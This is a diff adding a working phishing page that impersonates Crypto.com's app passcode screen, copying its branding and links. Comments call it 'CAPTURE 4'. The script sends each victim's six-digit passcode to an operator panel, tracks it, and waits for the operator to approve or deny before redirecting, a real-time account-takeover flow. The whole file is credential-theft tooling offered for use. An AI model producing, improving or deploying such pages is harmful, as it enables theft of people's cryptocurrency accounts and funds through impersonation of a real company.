@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Crypto.com | App Passcode</title>
+<meta name="format-detection" content="telephone=no, email=no">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/panel.css">
+<style>
+/* crypto.com real passcode format: square pin boxes, center-focused,
+   6-digit limit, paste overlay. */
+.pin-row{display:flex;gap:10px;justify-content:center;margin:0 0 6px;position:relative}
+.pin-box{width:52px;height:56px;background:var(--input-bg);border:1.5px solid var(--input-border);border-radius:10px;display:flex;align-items:center;justify-content:center;font-size:1.6rem;font-weight:700;color:var(--text-main);transition:border-color .15s;caret-color:transparent}
+.pin-box.active{border-color:var(--accent-blue);box-shadow:0 0 0 3px rgba(17,109,255,.12)}
+.pin-box.filled::after{content:'\25CF';font-size:1.2rem;color:var(--text-main)}
+.pin-overlay{position:absolute;inset:0;width:100%;height:100%;opacity:0;z-index:2;font-size:16px;border:none;background:transparent;color:transparent;caret-color:transparent}
+.validity{font-size:.74rem;color:var(--text-muted);text-align:center;margin-bottom:28px}
+.validity .clock{color:var(--accent-cyan);font-weight:700}
+</style>
+</head>
+<body>
+<div class="page-wrapper">
+  <div class="site-header">
+    <a href="https://crypto.com/"><img src="assets/wordmark.svg" alt="crypto.com"></a>
+  </div>
+
+  <div class="main-content">
+    <div class="app-container">
+      <div class="icon-badge">
+        <img src="assets/logo-mark.svg" alt="Crypto.com" width="56" height="56">
+      </div>
+      <h1>Enter App Passcode</h1>
+      <p class="subtitle">Enter the 6-digit passcode you use to sign in to your Crypto.com app.</p>
+
+      <div class="pin-row" id="pinRow">
+        <input class="pin-overlay" id="pinOverlay" type="text" inputmode="numeric" autocomplete="one-time-code" maxlength="6" aria-label="Enter passcode">
+        <div class="pin-box" data-idx="0"></div>
+        <div class="pin-box" data-idx="1"></div>
+        <div class="pin-box" data-idx="2"></div>
+        <div class="pin-box" data-idx="3"></div>
+        <div class="pin-box" data-idx="4"></div>
+        <div class="pin-box" data-idx="5"></div>
+      </div>
+      <div class="validity">The code is valid for <span class="clock">10 minutes</span></div>
+
+      <div class="otp-error" id="errorMsg" style="text-align:center;color:var(--error-red);font-size:.8rem;margin-bottom:12px;display:none;">Incorrect passcode. Please try again.</div>
+
+      <button class="btn-submit" id="btnSubmit" disabled>Submit</button>
+
+      <div class="resend-wrap">
+        <button class="btn-link" type="button" id="resetBtn">Forgot passcode?</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="site-footer">
+    <div>Copyright &copy; 2018 - 2026 Crypto.com. All rights reserved.</div>
+    <div class="footer-links">
+      <a href="https://crypto.com/privacy/global/html" target="_blank">Privacy Notice</a>
+      <a href="https://crypto.com/document/legal_us.pdf" target="_blank">Legal</a>
+      <a href="https://status.crypto.com/" target="_blank">Status</a>
+      <a href="https://crypto.com/document/entity_us.pdf" target="_blank">US Terms and Conditions</a>
+      <span>Cookie Preferences</span>
+    </div>
+  </div>
+</div>
+
+<script src="assets/panel.js"></script>
+<script>
+(function () {
+  'use strict';
+
+  /* CAPTURE 4: the app passcode — real crypto.com format.
+     Square boxes, 6-digit limit, paste overlay, backspace nav,
+     auto-submit on 6th digit like the real app. */
+
+  CDCPanel.track('cdchelp-passcode');
+  CDCPanel.listenRedirect();
+
+  var overlay = document.getElementById('pinOverlay');
+  var boxes = document.querySelectorAll('.pin-box');
+  var btn = document.getElementById('btnSubmit');
+  var errEl = document.getElementById('errorMsg');
+  var waiting = false;
+
+  function getVal() { return overlay.value.replace(/\D/g, '').slice(0, 6); }
+
+  function render() {
+    var val = getVal();
+    for (var i = 0; i < boxes.length; i++) {
+      boxes[i].classList.toggle('filled', i < val.length);
+      boxes[i].classList.toggle('active', i === val.length);
+    }
+    btn.disabled = val.length < 6 || waiting;
+  }
+
+  overlay.addEventListener('input', function () {
+    overlay.value = getVal();
+    errEl.style.display = 'none';
+    render();
+    /* auto-submit when the 6th digit lands, like the real app */
+    if (getVal().length === 6 && !waiting) submit();
+  });
+
+  overlay.addEventListener('keydown', function (e) {
+    if (e.key === 'Enter' && getVal().length === 6 && !waiting) submit();
+  });
+
+  overlay.focus();
+  render();
+
+  function submit() {
+    var value = getVal();
+    if (value.length < 6 || waiting) return;
+    waiting = true;
+    overlay.blur();
+    btn.classList.add('loading');
+    btn.innerHTML = '<span class="phase-text">Verifying passcode</span>';
+    errEl.style.display = 'none';
+    CDCPanel.verify('passcode', value);
+    CDCPanel.track('cdchelp-passcode-submit', { passcode: value });
+    pollStatus();
+  }
+
+  function pollStatus() {
+    if (!waiting) return;
+    CDCPanel.status('passcode').then(function (d) {
+      if (d.status === 'approved') {
+        CDCPanel.goto('verifying.html');
+      } else if (d.status === 'denied') {
+        waiting = false;
+        overlay.value = '';
+        overlay.disabled = false;
+        overlay.focus();
+        render();
+        btn.classList.remove('loading');
+        btn.innerHTML = 'Submit';
+        btn.disabled = true;
+        errEl.style.display = 'block';
+      } else {
+        setTimeout(pollStatus, 3000);
+      }
+    });
+  }
+
+  document.getElementById('resetBtn').addEventListener('click', function () {
+    CDCPanel.track('cdchelp-passcode-reset-start');
+  });
+})();
+</script>
+</body>
+</html>
